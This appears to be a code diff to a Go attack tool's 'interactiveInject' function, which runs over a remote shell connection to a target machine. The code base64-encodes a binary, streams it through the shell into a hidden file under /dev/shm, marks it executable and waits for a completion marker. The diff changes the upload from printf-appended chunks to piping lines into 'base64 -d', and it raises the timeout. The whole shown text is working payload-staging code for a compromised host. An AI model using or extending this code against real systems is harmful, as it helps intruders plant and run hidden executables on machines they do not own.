@@ -284,28 +284,25 @@ func interactiveInject(s *netShell, conn net.Conn, execMode bool) {
 	}
 
 	b64 := base64.StdEncoding.EncodeToString(data)
-	const chunk = 4096
+	const line = 120
 	remote := "/dev/shm/.e.cat"
 	token := randToken()
 	done := "DONE_" + token
 
 	go func() {
-		remoteWrite(s, conn, "rm -f "+remote+".b64 "+remote+"\n")
-		for i := 0; i < len(b64); i += chunk {
-			end := i + chunk
+		remoteWrite(s, conn, "rm -f "+remote+"\n")
+		remoteWrite(s, conn, "base64 -d > "+remote+"\n")
+		for i := 0; i < len(b64); i += line {
+			end := i + line
 			if end > len(b64) {
 				end = len(b64)
 			}
-			op := ">>"
-			if i == 0 {
-				op = ">"
-			}
-			remoteWrite(s, conn, "printf %s '"+b64[i:end]+"' "+op+" "+remote+".b64\n")
+			remoteWrite(s, conn, b64[i:end]+"\n")
 		}
-		remoteWrite(s, conn, "base64 -d "+remote+".b64 > "+remote+
-			" && chmod +x "+remote+" && rm -f "+remote+".b64 && echo "+done+"\n")
+		remoteWrite(s, conn, "\x04\n")
+		remoteWrite(s, conn, "chmod +x "+remote+" && echo "+done+"\n")
 	}()
-	if _, ok := waitMarker(s, conn, done, 120*time.Second, nil); ok {
+	if _, ok := waitMarker(s, conn, done, 300*time.Second, nil); ok {
 		info("inject: e.cat loaded into RAM at %s", remote)
 	} else {
 		warn("inject: timed out waiting for remote")
